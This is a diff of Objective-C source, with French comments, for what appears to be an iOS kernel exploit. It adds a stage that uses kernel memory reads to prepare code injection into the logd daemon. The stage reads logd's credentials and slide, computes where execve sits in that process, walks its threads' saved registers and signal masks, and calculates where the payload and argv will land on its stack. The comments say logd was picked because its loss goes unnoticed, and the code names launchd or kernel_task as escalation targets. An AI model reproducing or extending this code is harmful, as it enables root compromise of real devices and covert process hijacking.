@@ -1902,7 +1902,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v182 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v183 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -1978,37 +1978,197 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S20 (v182): la preuve d'execution en root =====
+        // ===== S21 (v183): tout ce qu'il faut pour injecter sur logd =====
         //
-        // Le constructeur (en haut du fichier) ecrit <conteneur>/Documents/r
-        // quand le binaire tourne en uid 0.  Ici on se contente de la relire :
-        // en lancement normal (uid 501) le fichier est absent, et c'est ce qu'on
-        // veut voir avant l'injection.
+        // Cible : logd (pid 35).  Choisie parce que sa perte ne se voit pas :
+        // configd gere la configuration reseau et systeme, pas logd.
+        //
+        // Mesure en LECTURE SEULE, tout ce dont l'injection aura besoin :
+        //   1. la preuve d'execution (Documents/r)
+        //   2. notre adresse d'execve, notre slide, donc l'adresse non glissee
+        //   3. le proc de la cible, son uid, son slide de cache partage
+        //   4. l'adresse d'execve DANS le cache de la cible
+        //   5. ses threads : etat lu deux fois, pointeurs saved/neon, siglist/sigmask
+        //   6. son sp sauvegarde -> frameSP -> l'adresse ou atterrira la charge utile
+        //
+        // KRW_TARGET_PID : pid de la cible (defaut 35 = logd).
+        // KRW_THREAD_SKIP : sauter les n premiers threads.
         {
+            const char *pidEnv = getenv("KRW_TARGET_PID");
+            int targetPid = pidEnv ? atoi(pidEnv) : 35;
+            const char *skipEnv = getenv("KRW_THREAD_SKIP");
+            int skip = skipEnv ? atoi(skipEnv) : 0;
+
+            // 1) preuve
             NSString *doc = NSSearchPathForDirectoriesInDomains(
                 NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-            NSString *path = [doc stringByAppendingPathComponent:@"r"];
+            NSString *proofPath = [doc stringByAppendingPathComponent:@"r"];
             NSString *content = nil;
-            if (path) {
-                content = [NSString stringWithContentsOfFile:path
+            if (proofPath) {
+                content = [NSString stringWithContentsOfFile:proofPath
                                                    encoding:NSUTF8StringEncoding
                                                       error:nil];
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S20_PROOF chemin=%@ present=%d contenu=%@",
-                path ?: @"(inconnu)", content ? 1 : 0,
-                content ?: @"(absent)"]];
+                @"S21_PROOF present=%d contenu=%@",
+                content ? 1 : 0, content ?: @"(absent)"]];
+
+            // 2) notre execve et notre slide
+            void *ex = dlsym(RTLD_DEFAULT, "execve");
+            uint64_t exAddr = (uint64_t)(uintptr_t)ex;
+            uint64_t exMasked = exAddr & 0x7fffffffffULL;
+            uint32_t mySlide = 0;
+            krw_kreadbuf(task + 0x644, &mySlide, sizeof(mySlide));
+            b1bOps++;
+            uint64_t exUnslid = exMasked - (uint64_t)mySlide;
             [self writeRunLog:[NSString stringWithFormat:
-                @"S20_UID uid=%u euid=%u gid=%u ops=%d",
-                (unsigned)getuid(), (unsigned)geteuid(), (unsigned)getgid(),
-                b1bOps]];
+                @"S21_LOCAL execve=%#llx masque=%#llx mon_slide=%#x "
+                @"non_glisse=%#llx ops=%d",
+                exAddr, exMasked, mySlide, exUnslid, b1bOps]];
+
+            // 3) la cible
+            uint64_t dc = 0, dt = 0, dp = 0, dthread = 0, dtro = 0, dcred = 0;
+            BOOL ok = [self chainResolveFull:targetPid c:&dc t:&dt p:&dp
+                                      thread:&dthread tro:&dtro
+                                  credential:&dcred];
+            b1bOps += 6;
+            char comm[17] = {0};
+            if (ok && dp && safe(dp) &&
+                krw_kreadbuf(dp + 0x55c, comm, 16) == KRWStatusOK) {
+                b1bOps++;
+            }
+            uint64_t dRo = 0, dCred2 = 0;
+            uint32_t dUid = 0xffffffff;
+            uint32_t dSlide = 0;
+            if (ok && dp && safe(dp)) {
+                if (krw_kreadbuf(dp + 0x18, &dRo, sizeof(dRo)) == KRWStatusOK) {
+                    b1bOps++;
+                    dRo = dec39(dRo);
+                    if (safe(dRo) &&
+                        krw_kreadbuf(dRo + 0x30, &dCred2, sizeof(dCred2)) ==
+                            KRWStatusOK) {
+                        b1bOps++;
+                        dCred2 = dec39(dCred2);
+                        if (safe(dCred2) &&
+                            krw_kreadbuf(dCred2 + 0x18, &dUid, sizeof(dUid)) ==
+                                KRWStatusOK) {
+                            b1bOps++;
+                        }
+                    }
+                }
+                // sa tache est incluse a dp+0x768, le slide est a task+0x644
+                if (safe(dp + 0x768 + 0x644) &&
+                    krw_kreadbuf(dp + 0x768 + 0x644, &dSlide, sizeof(dSlide)) ==
+                        KRWStatusOK) {
+                    b1bOps++;
+                }
+            }
+            uint64_t targetExecve = exUnslid + (uint64_t)dSlide;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S21_TARGET pid=%d ok=%d proc=%#llx nom=%s uid=%#x "
+                @"slide=%#x execve_cible=%#llx ops=%d",
+                targetPid, ok, dp, comm, dUid, dSlide, targetExecve, b1bOps]];
+
+            // 4) ses threads
+            if (ok && dp && safe(dp)) {
+                uint64_t headAddr = dp + 0x90;
+                uint64_t rawFirst = 0;
+                if (krw_kreadbuf(headAddr, &rawFirst, sizeof(rawFirst)) ==
+                    KRWStatusOK) {
+                    b1bOps++;
+                    uint64_t cur = dec39(rawFirst);
+                    int walked = 0;
+                    for (int i = 0; i < 8 && b1bOps < B1B_BUDGET - 8; i++) {
+                        if (!safe(cur)) break;
+                        uint64_t pair[2] = {0, 0};
+                        if (krw_kreadbuf(cur + 0x118, pair, sizeof(pair)) !=
+                            KRWStatusOK) {
+                            b1bOps++;
+                            break;
+                        }
+                        b1bOps++;
+                        uint64_t next = dec39(pair[0]);
+                        uint64_t tbase = cur - 0x5d0;
+                        walked++;
+
+                        if (walked > skip) {
+                            uint32_t st1 = 0, st2 = 0;
+                            if (safe(tbase + 0x1f0)) {
+                                krw_kreadbuf(tbase + 0x1f0, &st1, sizeof(st1));
+                                b1bOps++;
+                            }
+                            usleep(200000);
+                            if (safe(tbase + 0x1f0)) {
+                                krw_kreadbuf(tbase + 0x1f0, &st2, sizeof(st2));
+                                b1bOps++;
+                            }
+                            uint64_t rawSaved = 0, rawNeon = 0;
+                            uint64_t saved = 0, neon = 0;
+                            if (safe(tbase + 0x108)) {
+                                krw_kreadbuf(tbase + 0x108, &rawSaved,
+                                             sizeof(rawSaved));
+                                krw_kreadbuf(tbase + 0x118, &rawNeon,
+                                             sizeof(rawNeon));
+                                b1bOps += 2;
+                                saved = dec39(rawSaved);
+                                neon = dec39(rawNeon);
+                            }
+                            uint64_t sigw[2] = {0, 0};
+                            if (safe(cur + 0xf0) &&
+                                krw_kreadbuf(cur + 0xf0, sigw, sizeof(sigw)) ==
+                                    KRWStatusOK) {
+                                b1bOps++;
+                            }
+                            uint32_t siglist =
+                                (uint32_t)((sigw[0] >> 32) & 0xffffffffULL);
+                            uint32_t sigmask =
+                                (uint32_t)((sigw[1] >> 32) & 0xffffffffULL);
+
+                            // sp sauvegarde (arm_saved_state64 : sp a +0x100)
+                            uint64_t rawSp = 0;
+                            if (safe(saved + 0x100) &&
+                                krw_kreadbuf(saved + 0x100, &rawSp,
+                                             sizeof(rawSp)) == KRWStatusOK) {
+                                b1bOps++;
+                            }
+                            uint64_t userSP = rawSp & 0x7fffffffffULL;
+                            uint64_t frameSP =
+                                (userSP - 0x3d0 - 0x80) & ~0xfULL;
+                            uint64_t payloadAddr = frameSP + 0x1b0 + 16;
+                            uint64_t argvAddr = payloadAddr + 0x60;
+
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S21_THR n=%d uthread=%#llx thread=%#llx "
+                                @"etat=%#x->%#x stable=%d saved=%#llx "
+                                @"neon=%#llx neon_ok=%d siglist=%#x "
+                                @"sigmask=%#x ops=%d",
+                                walked, cur, tbase, st1, st2,
+                                (st1 == st2 && (st1 & 0xff) == 0x1) ? 1 : 0,
+                                saved, neon,
+                                (safe(neon) && ((neon & 0xf) == 0)) ? 1 : 0,
+                                siglist, sigmask, b1bOps]];
+                            [self writeRunLog:[NSString stringWithFormat:
+                                @"S21_GEO sp=%#llx userSP=%#llx frameSP=%#llx "
+                                @"charge=%#llx argv=%#llx",
+                                rawSp, userSP, frameSP, payloadAddr, argvAddr]];
+                        }
+                        if (!next) break;
+                        cur = next;
+                    }
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"S21_WALK walked=%d ops=%d", walked, b1bOps]];
+                }
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S21_RESULT pid=%d ops=%d budget=%d",
+                targetPid, b1bOps, B1B_BUDGET]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v182: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v183: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
